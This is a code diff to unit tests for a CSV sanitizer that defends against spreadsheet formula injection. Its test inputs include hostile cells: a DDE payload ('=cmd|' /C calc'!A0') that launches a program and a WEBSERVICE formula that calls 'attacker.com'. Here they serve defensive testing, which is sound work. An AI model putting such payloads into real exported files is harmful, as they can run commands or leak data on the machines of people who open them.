@@ -23,11 +23,13 @@ describe("SanitizeText & Data Formatting Utilities", () => {
     expect(sanitizeCsvCell("+100")).toBe('"\' +100"'.replace(" ", ""));
     expect(sanitizeCsvCell("-50")).toBe('"\' -50"'.replace(" ", ""));
     expect(sanitizeCsvCell("@SUM")).toBe('"\'@SUM"');
-    expect(sanitizeCsvCell("\tTAB_FORMULA")).toBe('"\'\tTAB_FORMULA"');
-    expect(sanitizeCsvCell("\rCR_FORMULA")).toBe('"\'\rCR_FORMULA"');
+    expect(sanitizeCsvCell("\t=SUM(1,2)")).toBe('"\'=SUM(1,2)"');
+    expect(sanitizeCsvCell("\r=SUM(1,2)")).toBe('"\'=SUM(1,2)"');
     expect(sanitizeCsvCell("|PIPE_FORMULA")).toBe('"\'|PIPE_FORMULA"');
     expect(sanitizeCsvCell("=cmd|' /C calc'!A0")).toBe('"\'=cmd|\' /C calc\'!A0"');
     expect(sanitizeCsvCell("=WEBSERVICE('http://attacker.com')")).toBe('"\'=WEBSERVICE(\'http://attacker.com\')"');
+    expect(sanitizeCsvCell("   =cmd|' /C calc'!A0")).toBe('"\'   =cmd|\' /C calc\'!A0"');
+    expect(sanitizeCsvCell("\x00\x1F=SUM(1,2)")).toBe('"\'=SUM(1,2)"');
     expect(sanitizeCsvCell('Normal "Title" Text')).toBe('"Normal ""Title"" Text"');
   });
 
